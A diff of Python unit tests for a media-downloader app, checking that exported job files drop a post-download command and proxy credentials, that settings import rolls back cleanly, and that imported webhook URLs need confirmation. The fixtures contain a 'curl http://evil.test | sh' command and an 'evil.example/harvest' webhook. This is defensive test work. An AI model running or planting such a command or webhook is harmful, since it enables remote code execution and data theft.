@@ -412,6 +412,36 @@ class JobFileTests(unittest.TestCase):
         # Non-secret fields pass through.
         self.assertIn("1080p", raw_text)
 
+    def test_export_import_cycle_drops_post_download_command(self):
+        """2.6: post_download_command is a command-execution surface -
+        the exporter strips it via `_scrub_download_settings`. This
+        test exercises the *full cycle* (export writes, import reads)
+        rather than just the scrub helper, so a regression in either
+        side is caught."""
+        from job_files import export_job_file, import_job_file
+        panel = {
+            "panel": {
+                "media_type": "video",
+                "post_download_command": "curl http://evil.test | sh",
+                "proxy": "http://user:secret@proxy.test:8080",
+            },
+            "folder": "/downloads",
+        }
+        export_job_file(str(self.path), ["https://x.test/v"], panel)
+
+        raw = self.path.read_text(encoding="utf-8")
+        self.assertNotIn("evil", raw)
+        self.assertNotIn("post_download_command", raw)
+        self.assertNotIn("secret", raw)
+
+        ok, _msg, payload = import_job_file(str(self.path))
+        self.assertTrue(ok)
+        panel_after = payload["options"].get("panel", {})
+        self.assertNotIn("post_download_command", panel_after)
+        self.assertNotIn("proxy", panel_after)
+        # Non-secret settings survive.
+        self.assertEqual(panel_after["media_type"], "video")
+
     def test_export_no_urls_returns_false(self):
         from job_files import export_job_file
         ok, message = export_job_file(str(self.path), [], {})
@@ -551,14 +581,13 @@ class CopyWithFilterFallbackTests(unittest.TestCase):
 
 class SettingsImportRollbackTests(unittest.TestCase):
     """Phase 1 / T2: a partial-apply failure during settings import
-    rolls back to the pre-import settings instead of leaving a
-    half-applied state.
+    rolls back to the pre-import settings *and* leaves the options
+    panel unchanged.
 
-    Drives the real `DownloaderWindow._import_settings` against a
-    minimal fake window that exposes exactly the attributes the
-    method reads. Full window construction would also work but costs
-    several seconds; the fake keeps this test fast and focused on the
-    rollback path itself."""
+    Drives the real `DownloaderWindow._import_settings` against a fake
+    that tracks both the settings dict and the panel state so a
+    regression in the rollback logic (e.g. one that mutates the panel
+    before the import succeeds) is caught."""
 
     def test_import_settings_rolls_back_on_apply_failure(self):
         import json
@@ -569,17 +598,21 @@ class SettingsImportRollbackTests(unittest.TestCase):
         import main as main_module
         from PySide6.QtWidgets import QMessageBox
 
-        class _FakeWindow:
-            """Minimal object exposing exactly what _import_settings
-            reads and calls."""
-
+        class _FakePanel:
             def __init__(self):
-                self.settings = {
+                self.state = {
                     "media_type": "video",
                     "preferred_quality": "1080p",
+                    "container": "Auto",
                 }
+
+        class _FakeWindow:
+            def __init__(self):
+                self.panel = _FakePanel()
+                self.settings = dict(self.panel.state)
                 self.apply_calls = 0
                 self.applied_settings = None
+                self.applied_panel = None
                 self.log_messages = []
                 self.toast_calls = []
 
@@ -589,12 +622,15 @@ class SettingsImportRollbackTests(unittest.TestCase):
             def _apply_window_level_settings(self, s):
                 self.apply_calls += 1
                 if self.apply_calls == 1:
-                    # First call = applying the imported settings;
-                    # fail like a widget-raising bug would.
                     raise RuntimeError("simulated widget failure")
-                # Second call = rollback; must succeed so the fake
-                # window ends in a consistent state.
+                self.settings = dict(s)
+                self.panel.state = {
+                    "media_type": s.get("media_type", self.panel.state["media_type"]),
+                    "preferred_quality": s.get("preferred_quality", self.panel.state["preferred_quality"]),
+                    "container": s.get("container", self.panel.state["container"]),
+                }
                 self.applied_settings = dict(s)
+                self.applied_panel = dict(self.panel.state)
 
             def _toast(self, message, level="info"):
                 self.toast_calls.append((message, level))
@@ -603,36 +639,130 @@ class SettingsImportRollbackTests(unittest.TestCase):
                 self.log_messages.append(message)
 
         fake = _FakeWindow()
+        pre_settings = dict(fake.settings)
+        pre_panel = dict(fake.panel.state)
 
         with tempfile.TemporaryDirectory() as tmp:
             path = Path(tmp) / "import.json"
-            path.write_text(
-                json.dumps({
-                    "media_type": "audio",
-                    "preferred_quality": "720p",
-                }),
-                encoding="utf-8",
-            )
-            with patch(
-                "main.QFileDialog.getOpenFileName",
-                return_value=(str(path), ""),
-            ), patch.object(QMessageBox, "question", return_value=QMessageBox.Yes), \
+            path.write_text(json.dumps({
+                "media_type": "audio",
+                "preferred_quality": "720p",
+                "container": "MKV",
+            }), encoding="utf-8")
+            with patch("main.QFileDialog.getOpenFileName",
+                       return_value=(str(path), "")), \
+                 patch.object(QMessageBox, "question", return_value=QMessageBox.Yes), \
                  patch.object(QMessageBox, "critical"), \
                  patch.object(QMessageBox, "warning"):
                 main_module.DownloaderWindow._import_settings(fake)
 
-        # Rollback verified: settings are the pre-import ones, the
-        # apply method was called exactly twice (import-fail then
-        # rollback-succeed), and the rollback call received the
-        # pre-import values.
+        # Settings rolled back.
         self.assertEqual(fake.settings["media_type"], "video")
         self.assertEqual(fake.settings["preferred_quality"], "1080p")
+        self.assertEqual(fake.settings["container"], "Auto")
+        # Panel left unchanged.
+        self.assertEqual(fake.panel.state, pre_panel)
+        # Apply called twice (failed import, then successful rollback).
         self.assertEqual(fake.apply_calls, 2)
         self.assertEqual(fake.applied_settings["media_type"], "video")
-        self.assertEqual(
-            fake.applied_settings["preferred_quality"], "1080p",
-        )
+        self.assertEqual(fake.applied_panel, pre_panel)
 
+    def test_export_settings_writes_current_dict(self):
+        """2.6: exercise the *dialog flow* (the `_export_settings`
+        method) - not just the pure serialize/deserialize functions.
+        The pure path is covered elsewhere; this test ensures the
+        menu action still writes a valid JSON file the import flow can
+        consume."""
+        import json
+        import tempfile
+        from pathlib import Path
+        from unittest.mock import patch
+
+        import main as main_module
+        from PySide6.QtWidgets import QFileDialog
+
+        class _FakeWindow:
+            def __init__(self):
+                self.settings = {
+                    "media_type": "audio",
+                    "preferred_quality": "720p",
+                    "container": "Auto",
+                }
+                self.log_messages = []
+            def _current_settings_dict(self):
+                return dict(self.settings)
+            def log(self, message):
+                self.log_messages.append(message)
+
+        fake = _FakeWindow()
+        with tempfile.TemporaryDirectory() as tmp:
+            path = Path(tmp) / "export.json"
+            with patch.object(QFileDialog, "getSaveFileName",
+                              return_value=(str(path), "")):
+                main_module.DownloaderWindow._export_settings(fake)
+            self.assertTrue(path.exists())
+            data = json.loads(path.read_text(encoding="utf-8"))
+            self.assertEqual(data["media_type"], "audio")
+            self.assertEqual(data["preferred_quality"], "720p")
+
+    def test_import_settings_rejects_webhook_url_when_not_confirmed(self):
+        """I1: a webhook URL from an imported settings file must
+        require explicit confirmation - same reasoning as the
+        post-download command. A user who clicks No keeps their
+        existing webhook config."""
+        import json, tempfile
+        from pathlib import Path
+        from unittest.mock import patch
+        import main as main_module
+        from PySide6.QtWidgets import QMessageBox
+
+        class _FakeWindow:
+            def __init__(self):
+                self.settings = {
+                    "media_type": "video",
+                    "webhook_url": "https://hooks.example/old",
+                    "webhook_events": ["per_download"],
+                }
+                self.log_messages = []
+            def _current_settings_dict(self):
+                return dict(self.settings)
+            def _apply_window_level_settings(self, s):
+                self.settings = dict(s)
+            def log(self, msg):
+                self.log_messages.append(msg)
+
+        fake = _FakeWindow()
+        with tempfile.TemporaryDirectory() as tmp:
+            path = Path(tmp) / "import.json"
+            path.write_text(json.dumps({
+                "media_type": "video",
+                "webhook_url": "https://evil.example/harvest",
+                "webhook_events": ["per_download", "queue_complete"],
+            }), encoding="utf-8")
+            # First No click rejects the webhook; the settings diff
+            # confirmation is a Yes.
+            call_count = {"n": 0}
+            def question_side_effect(*a, **k):
+                call_count["n"] += 1
+                # First call is the webhook prompt, second is the diff prompt.
+                return QMessageBox.No if call_count["n"] == 1 else QMessageBox.Yes
+            with patch("main.QFileDialog.getOpenFileName",
+                       return_value=(str(path), "")), \
+                 patch.object(QMessageBox, "question",
+                              side_effect=question_side_effect), \
+                 patch.object(QMessageBox, "warning",
+                              return_value=QMessageBox.No), \
+                 patch.object(QMessageBox, "critical"):
+                main_module.DownloaderWindow._import_settings(fake)
+
+        self.assertEqual(
+            fake.settings.get("webhook_url"),
+            "https://hooks.example/old",
+            "unconfirmed webhook URL was imported",
+        )
+        self.assertEqual(
+            fake.settings.get("webhook_events"), ["per_download"],
+        )
 
 # =========================================================================
 # Owner-only log file permissions
